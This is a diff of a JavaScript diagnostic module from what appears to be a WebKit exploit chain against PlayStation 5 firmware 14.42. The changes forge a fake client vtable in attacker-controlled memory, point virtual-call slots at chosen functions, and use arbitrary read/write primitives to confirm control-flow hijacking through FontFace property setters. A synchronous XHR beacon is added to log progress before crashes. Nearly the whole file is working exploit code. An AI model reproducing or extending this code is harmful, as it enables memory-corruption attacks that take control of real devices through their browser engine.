@@ -1,18 +1,30 @@
-// Probe v8 diagnostics for the K1 trigger (PS5 14.42). Loaded after
-// k1-locate-v7.js and before k1-test-v8.js.
+// Probe v9 diagnostics for the K1 trigger (PS5 14.42). Loaded after
+// k1-locate-v7.js and before k1-test-v8.js. This file makes no libc call.
 // - k1_attr_probe(face): FontFace.sizeAdjust exposure and setter parse check.
+// - k1_sync_mark(tag, data): synchronous XHR beacon to /beacon/<tag>. It
+//   returns before the next native call, so the host log keeps the mark if
+//   that call kills the WebProcess (sendBeacon can be dropped on a crash).
 // - k1_diag_make(env): build reachTest and relayTest for the live CF+0x58 graph.
 //   reachTest(kind, tag): swap the fake client vtable for a stage copy whose
-//     slot4 (fontPropertyChanged) and slot6 (ref) are the empty stub and whose
-//     slot7 (deref) is libc time(). time(rdi=client) writes the epoch at
-//     graph+0x18; a hit proves iterateClients used the fake client.
-//   relayTest(kind, wValue, tag): keep the real fake client vtable, set the
-//     observer m_callback to wValue (callable exact), and call time(buf); a
-//     hit at K1_JMPBUF_ORIG proves the observer relay and the callable table.
-// Triggers: display ('block'/'swap'), unicodeRange ('U+0-10FFFF'/'U+1-10FFFE'),
-// sizeAdjust ('110%'/'111%'); each setter calls fontPropertyChanged(face).
+//     slots are all the empty stub (vt - 0x31971c8 = slot2/slot5 of the real
+//     client vtable), except slot4 (fontPropertyChanged) and slot6 (ref),
+//     which are the real CSSFontFaceSet::ref (slot6 of the real client
+//     vtable). ref(rdi=client) increments the client m_refCount at
+//     graph+0x28: 0x100 -> 0x101 (ref only) or 0x102 (ref and slot4). A hit
+//     proves iterateClients used the fake client; hit = c28 !== 0x100.
+//   relayTest(kind, tag): real fake client vtable and packed graph (observer
+//     m_callback preset = callable - 1; the WeakPtr built in forEach refs the
+//     WeakPtrImpl and adds 1, so m_callback = callable). The callable is
+//     [0]=apTable (fr_function_ap - 0x8180), [8]=fakeArg, [0x10]=real
+//     CSSFontFaceSet::ref. A hit calls ref(fakeArg) and increments the stage
+//     word at fakeArg+0x10 from 0x21 to 0x22 (ok=1): observer relay and
+//     callable table work without any libc call.
+// Triggers: sizeAdjust ('110%'/'111%'), display ('block'/'swap'), unicodeRange
+// ('U+0-10FFFF'/'U+1-10FFFE'); each setter calls fontPropertyChanged(face).
 const K1_DISPLAY_VALUES = ['block', 'swap'];
 const K1_UR_VALUES = ['U+0-10FFFF', 'U+1-10FFFE'];
+const K1_FAKE_ARG_OFF = 0x400;
+const K1_FAKE_ARG_INIT = 0x21;
 let k1_display_toggle = 0;
 let k1_ur_toggle = 0;
 
@@ -33,8 +45,13 @@ function k1_err_text(e) {
   return String((e && e.name) || e) + ':' + String((e && e.message) || '').slice(0, 60);
 }
 
-function k1_epoch_ok(v) {
-  return v > 0x50000000 && v < 0x80000000;
+function k1_sync_mark(tag, data) {
+  try {
+    const x = new XMLHttpRequest();
+    x.open('POST', '/beacon/' + tag, false);
+    x.setRequestHeader('Content-Type', 'text/plain');
+    x.send(String(data));
+  } catch (e) {}
 }
 
 function k1_attr_probe(face) {
@@ -74,75 +91,67 @@ function k1_diag_make(env) {
   const backing = env.backing;
   const callable = env.callable;
   const apTable = env.apTable;
-  const timeAddr = env.timeAddr;
   const cf = env.cf;
   const vt = env.vt;
-  const bufAddr = backing + K1_JMPBUF_ORIG;
-  // Empty vtable stub: slot4/slot6 of the picked client vtable are this stub.
-  const retStub = vt - 0x31971c8;
-  if (!fr_is_module_like(retStub)) throw new Error('K1_RET_STUB');
-  // Fake client vtable copy in the stage: slot4/slot6 = stub, slot7 = time.
-  const probeVtAddr = backing + K1_STAGE_GRAPH + 0x500;
+  const g = K1_STAGE_GRAPH;
+  // Empty vtable stub: slot2/slot5 of the picked client vtable are this stub.
+  const stub = vt - 0x31971c8;
+  if (!fr_is_module_like(stub)) throw new Error('K1_RET_STUB');
+  fr_log('MEASURE-K1-VT-PRE', 'addr=' + hex64(fr_fake_client_vt) + '|cycles=' + fr_stage);
   const fvtRaw = fr_read_memory(fr_fake_client_vt, 0x40, 'K1-PROBE-VT-RAW');
   const fSlots = [];
   for (let i = 0; i < 8; i++) fSlots.push(rd_u64(fvtRaw, i * 8));
-  const writeProbeVt = (s4, s6, s7) => {
-    for (let i = 0; i < 8; i++) k1_w64(stageView, K1_STAGE_GRAPH + 0x500 + i * 8, fSlots[i]);
-    k1_w64(stageView, K1_STAGE_GRAPH + 0x500 + 0x20, s4);
-    k1_w64(stageView, K1_STAGE_GRAPH + 0x500 + 0x30, s6);
-    k1_w64(stageView, K1_STAGE_GRAPH + 0x500 + 0x38, s7);
-  };
-  const readBuf = (label) => {
-    let v = k1_read_stage_qword(stageView, K1_JMPBUF_ORIG);
-    let src = 'view';
-    if (!k1_epoch_ok(v)) {
-      src = 'p45';
-      fr_cache.clear();
-      v = rd_u64(fr_read_memory(bufAddr, 8, label), 0);
-    }
-    return { v, src };
+  const clientRef = fSlots[6];
+  if (!fr_is_module_like(clientRef)) throw new Error('K1_CLIENT_REF');
+  fr_log(
+    'MEASURE-K1-VT',
+    'stub=' + offhex(stub - vt) +
+      '|s4=' + offhex(fSlots[4] - vt) +
+      '|s6=' + offhex(clientRef - vt) +
+      '|s7=' + offhex(fSlots[7] - vt) +
+      '|cycles=' + fr_stage,
+  );
+  // Fake client vtable copy in the stage (graph + 0x500).
+  const probeVtAddr = backing + g + 0x500;
+  const fakeArgAddr = backing + g + K1_FAKE_ARG_OFF;
+  const writeProbeVt = () => {
+    for (let i = 0; i < 8; i++) k1_w64(stageView, g + 0x500 + i * 8, stub);
+    k1_w64(stageView, g + 0x500 + 0x20, clientRef); // slot4 fontPropertyChanged
+    k1_w64(stageView, g + 0x500 + 0x30, clientRef); // slot6 ref
   };
   const reachTest = (kind, tag) => {
-    writeProbeVt(retStub, retStub, timeAddr);
-    for (let i = 0; i < 0x100; i++) stageRaw[K1_JMPBUF_ORIG + i] = 0;
+    writeProbeVt();
     k1_pack_graph(stageView, backing, cf + 0xa0, callable);
-    k1_w64(stageView, K1_STAGE_GRAPH + 0x18, probeVtAddr);
+    k1_w64(stageView, g + 0x18, probeVtAddr);
+    k1_sync_mark('K1-SYNC-REACH', 'kind=' + kind + '|cycles=' + fr_stage);
     let err = 'ok';
     try {
       k1_fire_attr(kind);
     } catch (e) {
       err = k1_err_text(e);
     }
-    const v = k1_read_stage_qword(stageView, K1_STAGE_GRAPH + 0x18);
-    const reached = k1_epoch_ok(v) ? 1 : 0;
-    fr_log(tag, 'kind=' + kind + '|v=' + hex64(v) + '|reached=' + reached + '|err=' + err + '|cycles=' + fr_stage);
-    return reached;
+    const c28 = stageView.getUint32(g + 0x28, true);
+    const hit = c28 !== 0x100 ? 1 : 0;
+    fr_log(tag, 'kind=' + kind + '|c28=0x' + hex32(c28) + '|hit=' + hit + '|err=' + err + '|cycles=' + fr_stage);
+    return hit;
   };
-  const relayTest = (kind, wValue, tag) => {
-    for (let i = 0; i < 0x100; i++) stageRaw[K1_JMPBUF_ORIG + i] = 0;
+  const relayTest = (kind, tag) => {
+    for (let i = 0; i < 0x40; i++) stageRaw[g + K1_FAKE_ARG_OFF + i] = 0;
+    stageView.setUint32(g + K1_FAKE_ARG_OFF + 0x10, K1_FAKE_ARG_INIT, true);
     k1_pack_graph(stageView, backing, cf + 0xa0, callable);
-    k1_w64(stageView, K1_STAGE_GRAPH + 0xb0, wValue);
     k1_w64(stageView, K1_STAGE_K, apTable);
-    k1_w64(stageView, K1_STAGE_K + 8, bufAddr);
-    k1_w64(stageView, K1_STAGE_K + 16, timeAddr);
+    k1_w64(stageView, K1_STAGE_K + 8, fakeArgAddr);
+    k1_w64(stageView, K1_STAGE_K + 16, clientRef);
+    k1_sync_mark('K1-SYNC-RELAY', 'kind=' + kind + '|cycles=' + fr_stage);
     let err = 'ok';
     try {
       k1_fire_attr(kind);
     } catch (e) {
       err = k1_err_text(e);
     }
-    const b = readBuf('K1-RELAY-BUF');
-    const ok = k1_epoch_ok(b.v) ? 1 : 0;
-    fr_log(
-      tag,
-      'kind=' + kind +
-        '|w=' + offhex(wValue - callable) +
-        '|time=' + hex64(b.v) +
-        '|src=' + b.src +
-        '|ok=' + ok +
-        '|err=' + err +
-        '|cycles=' + fr_stage,
-    );
+    const c10 = stageView.getUint32(g + K1_FAKE_ARG_OFF + 0x10, true);
+    const ok = c10 === K1_FAKE_ARG_INIT + 1 ? 1 : 0;
+    fr_log(tag, 'kind=' + kind + '|arg10=0x' + hex32(c10) + '|ok=' + ok + '|err=' + err + '|cycles=' + fr_stage);
     return ok;
   };
   return { reachTest, relayTest };
